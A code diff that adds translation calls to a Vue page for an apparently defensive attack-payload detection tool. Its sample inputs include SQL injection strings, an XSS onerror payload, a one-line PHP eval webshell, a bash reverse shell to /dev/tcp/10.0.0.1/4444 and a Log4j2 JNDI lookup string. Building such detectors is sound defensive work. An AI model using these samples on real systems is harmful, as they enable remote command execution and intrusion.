@@ -1,5 +1,5 @@
 <template>
-  <n-card :bordered="false" class="proCard" title="攻击载荷检测">
+  <n-card :bordered="false" class="proCard" :title="$t('攻击载荷检测')">
     <n-tabs v-model:value="activeTab" type="line" animated @update:value="onTabChange">
       <n-tab v-for="t in tabList" :key="t.key" :name="t.key" :tab="t.title" />
     </n-tabs>
@@ -18,18 +18,18 @@
       </n-space>
       <n-space class="py-2">
         <n-button type="primary" :loading="formBtnLoading" @click="textSubmit">
-          {{ activeTab === 'auto' ? '智能识别' : '提交检测' }}
+          {{ activeTab === 'auto' ? $t('智能识别') : $t('提交检测') }}
         </n-button>
-        <n-button @click="resetForm">重置</n-button>
+        <n-button @click="resetForm">{{ $t('重置') }}</n-button>
         <n-dropdown
           v-if="activeTab === 'auto'"
           trigger="click"
           :options="autoSampleOptions"
           @select="fillAutoSample"
         >
-          <n-button>示例</n-button>
+          <n-button>{{ $t('示例') }}</n-button>
         </n-dropdown>
-        <n-button v-else @click="fillSample">示例</n-button>
+        <n-button v-else @click="fillSample">{{ $t('示例') }}</n-button>
       </n-space>
     </n-form>
 
@@ -44,7 +44,7 @@
             :type="it.found ? 'error' : 'default'"
             size="small"
           >
-            {{ it.title }}{{ it.found ? ' 命中' : '' }}
+            {{ it.title }}{{ it.found ? ' ' + $t('命中') : '' }}
           </n-tag>
         </n-space>
         <div style="white-space: pre-wrap; word-break: break-all">{{ autoResult.detail }}</div>
@@ -55,7 +55,7 @@
             type="primary"
             @click="gotoType(autoResult.type)"
           >
-            查看「{{ autoResult.title }}」检测记录
+            {{ $t('查看「{title}」检测记录', { title: autoResult.title }) }}
           </n-button>
           <n-button
             v-else-if="autoResult.type === 'log4j2'"
@@ -63,7 +63,7 @@
             type="primary"
             @click="router.push({ name: 'log4j2' })"
           >
-            前往 Log4j2 工具解析
+            {{ $t('前往 Log4j2 工具解析') }}
           </n-button>
         </n-space>
       </n-space>
@@ -88,7 +88,7 @@
       <template #tableTitle>
         <n-button type="primary" @click="addTable">
           <template #icon><n-icon><PlusOutlined /></n-icon></template>
-          添加检测任务
+          {{ $t('添加检测任务') }}
         </n-button>
         <n-button @click="uploadFile">
           <template #icon><n-icon><PlusOutlined /></n-icon></template>
@@ -97,15 +97,15 @@
       </template>
 
       <template #toolbar>
-        <n-button type="primary" @click="reloadTable">刷新数据</n-button>
+        <n-button type="primary" @click="reloadTable">{{ $t('刷新数据') }}</n-button>
       </template>
     </BasicTable>
 
-    <n-modal v-model:show="showModal" :show-icon="false" preset="dialog" title="添加检测任务">
+    <n-modal v-model:show="showModal" :show-icon="false" preset="dialog" :title="$t('添加检测任务')">
       <n-form :model="formParams" ref="modalFormRef" label-placement="left" :label-width="80" class="py-4">
         <n-form-item :label="current.title" path="fileId">
           <n-select
-            placeholder="请选择文件"
+            :placeholder="$t('请选择文件')"
             label-field="label"
             value-field="value"
             children-field="children"
@@ -118,8 +118,8 @@
 
       <template #action>
         <n-space>
-          <n-button @click="() => (showModal = false)">取消</n-button>
-          <n-button type="info" :loading="formBtnLoading" @click="confirmForm">开始检测</n-button>
+          <n-button @click="() => (showModal = false)">{{ $t('取消') }}</n-button>
+          <n-button type="info" :loading="formBtnLoading" @click="confirmForm">{{ $t('开始检测') }}</n-button>
         </n-space>
       </template>
     </n-modal>
@@ -143,6 +143,7 @@ import {
 import { payloadColumns, webshellColumns } from './columns';
 import { PlusOutlined } from '@vicons/antd';
 import { useRouter } from 'vue-router';
+import { t } from '@/locales';
 
 const router = useRouter();
 const message = useMessage();
@@ -155,20 +156,20 @@ const formBtnLoading = ref(false);
 const fileList = ref<Array<any>>([]);
 const lastResult = ref<any>(null);
 
-// 各检测类型的差异化配置
-const TAB_CONFIG: Record<string, any> = {
+// 各检测类型的差异化配置（函数形式，保证语言切换后重算）
+const TAB_CONFIG = (): Record<string, any> => ({
   auto: {
-    title: '智能识别',
-    placeholder: '粘贴任意载荷内容，自动识别攻击类别并调用对应引擎检测',
+    title: t('智能识别'),
+    placeholder: t('粘贴任意载荷内容，自动识别攻击类别并调用对应引擎检测'),
     sample: '',
   },
   sqli: {
-    title: 'SQLi检测',
+    title: t('SQLi检测'),
     field: 'payload',
     storeType: 'payload',
-    placeholder: '填写 sqli payload 内容',
+    placeholder: t('填写 sqli payload 内容'),
     sample: `) or true--","' or 'x'='x","'`,
-    uploadText: '上传payload文件',
+    uploadText: t('上传payload文件'),
     uploadRoute: 'payload-list',
     columns: payloadColumns,
     list: getTableRiskSqliList,
@@ -177,12 +178,12 @@ const TAB_CONFIG: Record<string, any> = {
     del: delTableRiskSqliList,
   },
   xss: {
-    title: 'XSS检测',
+    title: t('XSS检测'),
     field: 'payload',
     storeType: 'payload',
-    placeholder: '填写 xss payload 内容',
+    placeholder: t('填写 xss payload 内容'),
     sample: `IMG SRC=/ onerror="alert(String.fromCharCode(88,83,83))`,
-    uploadText: '上传payload文件',
+    uploadText: t('上传payload文件'),
     uploadRoute: 'payload-list',
     columns: payloadColumns,
     list: getTableRiskXSSList,
@@ -191,14 +192,14 @@ const TAB_CONFIG: Record<string, any> = {
     del: delTableRiskXSSList,
   },
   webshell: {
-    title: 'Webshell检测',
+    title: t('Webshell检测'),
     field: 'webshell',
     storeType: 'webshell',
-    placeholder: '填写 webshell 文件内容（支持 jsp/php/asp/aspx，可识别 base64/gzip/hex/xor 等编码混淆）',
+    placeholder: t('填写 webshell 文件内容（支持 jsp/php/asp/aspx，可识别 base64/gzip/hex/xor 等编码混淆）'),
     sample: `<?php @eval($_POST['cmd']); ?>`,
     // 内置示例样本名（webshell 仓库中的种子文件），命中时优先载入其内容
     sampleName: '1.jsp',
-    uploadText: '上传webshell文件',
+    uploadText: t('上传webshell文件'),
     uploadRoute: 'webshell-list',
     columns: webshellColumns,
     list: getTableRiskWebshellList,
@@ -207,12 +208,12 @@ const TAB_CONFIG: Record<string, any> = {
     del: delTableRiskWebshellList,
   },
   bash: {
-    title: 'Bash命令检测',
+    title: t('Bash命令检测'),
     field: 'payload',
     storeType: 'payload',
-    placeholder: '填写 bash 命令内容（支持混淆还原检测）',
+    placeholder: t('填写 bash 命令内容（支持混淆还原检测）'),
     sample: `bash -i >& /dev/tcp/10.0.0.1/4444 0>&1`,
-    uploadText: '上传payload文件',
+    uploadText: t('上传payload文件'),
     uploadRoute: 'payload-list',
     columns: payloadColumns,
     list: getTableRiskBASHList,
@@ -220,18 +221,18 @@ const TAB_CONFIG: Record<string, any> = {
     once: addOnceRiskBASHList,
     del: delTableRiskBASHList,
   },
-};
+});
 
-const tabList = [
-  { key: 'auto', title: '智能识别' },
-  { key: 'sqli', title: 'SQLi检测' },
-  { key: 'xss', title: 'XSS检测' },
-  { key: 'webshell', title: 'Webshell检测' },
-  { key: 'bash', title: 'Bash命令检测' },
-];
+const tabList = computed(() => [
+  { key: 'auto', title: t('智能识别') },
+  { key: 'sqli', title: t('SQLi检测') },
+  { key: 'xss', title: t('XSS检测') },
+  { key: 'webshell', title: t('Webshell检测') },
+  { key: 'bash', title: t('Bash命令检测') },
+]);
 
 const activeTab = ref('auto');
-const current = computed(() => TAB_CONFIG[activeTab.value]);
+const current = computed(() => TAB_CONFIG()[activeTab.value]);
 
 const initialText = { payload: '' };
 const textValue = reactive({ ...initialText });
@@ -243,9 +244,9 @@ const params = ref({
   pageSize: 10,
 });
 
-const actionColumn = reactive({
+const actionColumn = computed(() => ({
   width: 160,
-  title: '操作',
+  title: t('操作'),
   key: 'action',
   fixed: 'right',
   render(record) {
@@ -253,7 +254,7 @@ const actionColumn = reactive({
       style: 'button',
       actions: [
         {
-          label: '删除',
+          label: t('删除'),
           onClick: handleDelete.bind(null, record),
           ifShow: () => true,
           auth: ['basic_list'],
@@ -261,7 +262,7 @@ const actionColumn = reactive({
       ],
     });
   },
-});
+}));
 
 function onTabChange() {
   lastResult.value = null;
@@ -280,13 +281,13 @@ const autoSamples: Record<string, string> = {
   log4j2: `\${jndi:ldap://127.0.0.1:1389/Exploit}`,
 };
 
-const autoSampleOptions = [
-  { label: 'SQL注入', key: 'sqli' },
+const autoSampleOptions = computed(() => [
+  { label: t('SQL注入'), key: 'sqli' },
   { label: 'XSS', key: 'xss' },
   { label: 'Webshell', key: 'webshell' },
-  { label: 'Bash命令', key: 'bash' },
+  { label: t('Bash命令'), key: 'bash' },
   { label: 'Log4j2 JNDI', key: 'log4j2' },
-];
+]);
 
 function gotoType(type: string) {
   activeTab.value = type;
@@ -328,23 +329,23 @@ function detectSubmit() {
       const r = j.result ?? {};
       const items = r.items || [];
       const detail = items
-        .map((it) => `[${it.found ? '命中' : '未检出'}] ${it.title}: ${typeof it.result === 'string' ? it.result : JSON.stringify(it.result)}`)
+        .map((it) => `[${it.found ? t('命中') : t('未检出')}] ${it.title}: ${typeof it.result === 'string' ? it.result : JSON.stringify(it.result)}`)
         .join('\n');
       autoResult.value = {
         found: !!r.found,
         type: r.type || '',
-        title: r.found ? `识别为「${r.title}」` : j.message || '未识别出攻击类别',
+        title: r.found ? t('识别为「{title}」', { title: r.title }) : j.message || t('未识别出攻击类别'),
         items,
         detail,
       };
       if (r.found) {
-        message.success(`识别为 ${r.title}`);
+        message.success(t('识别为 {title}', { title: r.title }));
       } else {
-        message.info(j.message || '未识别出攻击类别');
+        message.info(j.message || t('未识别出攻击类别'));
       }
     })
     .catch(() => {
-      message.error('检测请求失败');
+      message.error(t('检测请求失败'));
     })
     .finally(() => {
       formBtnLoading.value = false;
@@ -383,14 +384,14 @@ function addTable() {
 function confirmForm(e) {
   e.preventDefault();
   if (!formParams.fileId) {
-    message.error('请选择文件');
+    message.error(t('请选择文件'));
     return;
   }
   formBtnLoading.value = true;
   const body: any = {};
   body[current.value.field] = formParams.fileId;
   current.value.submit(body);
-  message.success('新建成功');
+  message.success(t('新建成功'));
   setTimeout(() => {
     showModal.value = false;
     reloadTable();
@@ -433,20 +434,20 @@ function showOnceResult(resp) {
   if (inner && typeof inner === 'object' && !Array.isArray(inner)) {
     // webshell / bash 返回结构化对象
     found = inner.webshell === true || inner.found === true;
-    title = inner.result || jres.message || '检测完成';
+    title = inner.result || jres.message || t('检测完成');
     const parts: string[] = [];
-    if (inner.score !== undefined) parts.push(`评分: ${inner.score}`);
-    if (inner.lang) parts.push(`语言: ${inner.lang}`);
-    if (inner.hits && inner.hits.length) parts.push(`命中特征: ${inner.hits.join(', ')}`);
-    if (inner.chain) parts.push(`解码链: ${inner.chain}`);
-    if (inner.steps && inner.steps.length) parts.push(`还原步骤: ${inner.steps.join(', ')}`);
+    if (inner.score !== undefined) parts.push(`${t('评分')}: ${inner.score}`);
+    if (inner.lang) parts.push(`${t('语言')}: ${inner.lang}`);
+    if (inner.hits && inner.hits.length) parts.push(`${t('命中特征')}: ${inner.hits.join(', ')}`);
+    if (inner.chain) parts.push(`${t('解码链')}: ${inner.chain}`);
+    if (inner.steps && inner.steps.length) parts.push(`${t('还原步骤')}: ${inner.steps.join(', ')}`);
     if (inner.normalized && inner.normalized !== textValue.payload)
-      parts.push(`还原结果: ${inner.normalized}`);
-    if (inner.code) parts.push(`解码代码:\n${inner.code}`);
+      parts.push(`${t('还原结果')}: ${inner.normalized}`);
+    if (inner.code) parts.push(`${t('解码代码')}:\n${inner.code}`);
     detail = parts.join('\n');
   } else {
     // sqli / xss 返回字符串结果
-    title = (typeof inner === 'string' && inner) || jres.message || '检测完成';
+    title = (typeof inner === 'string' && inner) || jres.message || t('检测完成');
     found = jres.code === 20000;
   }
 
@@ -461,7 +462,7 @@ function showOnceResult(resp) {
 function textSubmit(e) {
   e.preventDefault();
   if (!textValue.payload) {
-    message.error('请填写检测内容');
+    message.error(t('请填写检测内容'));
     return;
   }
   if (activeTab.value === 'auto') {
@@ -477,7 +478,7 @@ function textSubmit(e) {
       showOnceResult(resp);
     })
     .catch(() => {
-      message.error('检测请求失败');
+      message.error(t('检测请求失败'));
     })
     .finally(() => {
       formBtnLoading.value = false;
